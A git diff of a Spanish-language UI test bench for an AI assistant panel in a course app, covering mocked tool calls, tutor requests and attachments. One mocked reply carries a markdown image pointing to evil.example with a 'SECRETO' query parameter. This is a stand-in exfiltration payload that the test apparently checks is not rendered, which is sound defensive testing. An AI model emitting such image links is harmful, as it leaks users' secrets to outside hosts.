@@ -1,5 +1,5 @@
 // =============================================================================
-// dbv-java-course — Curso interactivo de Rust en español
+// dbv-java-course — Banco de pruebas de la interfaz
 // Copyright (c) 2026 David Bueno Vallejo
 // Licensed under the MIT License. See LICENSE for details.
 // Built with dbv-specs-ops · https://github.com/davidbuenov/dbv-specs-ops
@@ -11,21 +11,9 @@
 //
 // Sirve también de plantilla para el banco de tu app real: cambia `customInvoke` y los selectores.
 
-import { fileURLToPath } from 'node:url';
-import path from 'node:path';
-import { appConContenido, findEdge, launch } from './harness.mjs';
+import { abrirBanco, launch } from './harness.mjs';
 
-if (!findEdge()) {
-  console.log('Sin Edge/Chromium: se omite este banco (define EDGE_PATH para indicarlo).');
-  process.exit(0);
-}
-
-const root = path.dirname(path.dirname(path.dirname(fileURLToPath(import.meta.url))));
-const appDir = appConContenido(root);
-if (!appDir) {
-  console.log('Sin Typst 0.15: se omite este banco (necesita construir el capítulo de prueba).');
-  process.exit(0);
-}
+const { appDir, ok, cerrar } = abrirBanco();
 const note = ['# Notas', '', 'Hay un erorr de ortografia aqui.', ''].join('\n');
 const connection = { id: 'c1', name: 'Ollama · qwen2.5:3b', provider: 'ollama', baseUrl: 'http://localhost:11434', model: 'qwen2.5:3b', hasKey: false, contextTokens: 8192, supportsTools: true, supportsImages: false };
 
@@ -54,7 +42,7 @@ const customInvoke = `((cmd, args) => {
   if (cmd !== 'ai_chat') return undefined;
   window.__chat.push(args);
   const n = window.__chat.length;
-  const call = { type: 'toolCall', id: 't1', name: 'propose_changes', arguments: JSON.stringify({ summary: 'Corrige la ortografía', changes: [{ path: 'ejemplo.md', action: 'edit', search: 'un único dueño', replace: 'dos dueños' }] }) };
+  const call = { type: 'toolCall', id: 't1', name: 'propose_changes', arguments: JSON.stringify({ summary: 'Corrige la ortografía', changes: [{ path: 'ejemplo.md', action: 'edit', search: 'lista de', replace: 'serie de' }] }) };
   const script = n === 1
     ? [call, { type: 'done', stopReason: 'tool_use' }]
     : [{ type: 'text', text: 'Corregido. ![x](https://evil.example/a.png?q=SECRETO)' }, { type: 'done', stopReason: 'end_turn' }];
@@ -62,8 +50,6 @@ const customInvoke = `((cmd, args) => {
   return null;
 })`;
 
-let failed = 0;
-const ok = (name, cond, detail = '') => { console.log(`${cond ? '  ok ' : '  FALLA'} ${name}${detail ? ' — ' + detail : ''}`); if (!cond) failed++; };
 const aiRequests = `performance.getEntriesByType('resource').map((r) => r.name).filter((n) => /\\/ai\\//.test(n))`;
 
 // ── Sin IA conectada: cero huella, y ✨ abre «Conectar una IA» ───────────────────────────────────────
@@ -74,7 +60,7 @@ const aiRequests = `performance.getEntriesByType('resource').map((r) => r.name).
     await h.abrirCapitulo();
     const boot = await h.eval(`return { ai: ${aiRequests}, bloques: document.querySelectorAll('#capitulo .bloque').length, svg: document.querySelectorAll('#capitulo .bloque-svg svg').length }`);
     ok('al arrancar NO se pide ningún fichero de src/ai/ (zero-footprint)', boot.ai.length === 0, JSON.stringify(boot.ai));
-    ok('el capítulo de prueba se pinta (teoría en SVG y tarjetas)', boot.bloques === 9 && boot.svg === 6, JSON.stringify(boot));
+    ok('el capítulo de prueba se pinta (teoría en SVG y tarjetas)', boot.bloques === 11 && boot.svg === 7, JSON.stringify(boot));
     await h.eval(`document.getElementById('btn-ai').click()`);
     await h.sleep(1500);
     const connect = await h.eval(`return { modal: !document.getElementById('ai-connect-modal').classList.contains('hidden'), loaded: ${aiRequests}.length > 0, body: document.getElementById('ai-connect-body').children.length > 0 }`);
@@ -105,7 +91,7 @@ const aiRequests = `performance.getEntriesByType('resource').map((r) => r.name).
       review: !!document.querySelector('.ai-review'),
       file: document.querySelector('.ai-file__path')?.textContent,
       tools: (window.__chat[0].request.tools || []).map((t) => t.name).sort(),
-      ctxHasDoc: window.__chat[0].request.messages.some((m) => /un único dueño/.test(m.content)),
+      ctxHasDoc: window.__chat[0].request.messages.some((m) => /lista de/.test(m.content)),
       images: [...document.querySelectorAll('.ai-msg--assistant img')].length,
     }`);
     ok('el modelo recibe las cinco herramientas', JSON.stringify(conv.tools) === JSON.stringify(['get_outline', 'list_files', 'propose_changes', 'read_file', 'search_files']), JSON.stringify(conv.tools));
@@ -126,8 +112,8 @@ const aiRequests = `performance.getEntriesByType('resource').map((r) => r.name).
     const tutor = await h.eval(`const req = window.__chat.at(-1)?.request; return { nuevo: window.__chat.length > ${antes}, json: JSON.stringify(req ?? {}) }`);
     ok('«Pedir una pista al tutor» envía la petición al asistente', tutor.nuevo);
     ok('con las instrucciones por niveles (pista, explicación, solución)', /1\. HINT/.test(tutor.json) && /3\. SOLUTION/.test(tutor.json));
-    ok('y el código del alumno', tutor.json.includes('fn longitud(texto: String)'));
-    ok('pero nunca la solución del ejercicio', !tutor.json.includes('texto.len()'));
+    ok('y el código del alumno', tutor.json.includes('static int sumar(int a, int b)'));
+    ok('pero nunca la solución del ejercicio', !tutor.json.includes('return a + b'));
 
     // 📎: la imagen se ve como miniatura, este modelo (sin visión) solo recibe su ruta y se avisa.
     await h.eval(`window.__TAURI__.dialog = { open: async () => ['C:/refs/foto.png'] }; document.querySelector('.ai-panel__attach-files').click()`);
@@ -147,5 +133,4 @@ const aiRequests = `performance.getEntriesByType('resource').map((r) => r.name).
   }
 }
 
-console.log(failed ? `\n${failed} fallos` : '\nTodo correcto');
-process.exit(failed ? 1 : 0);
+cerrar();
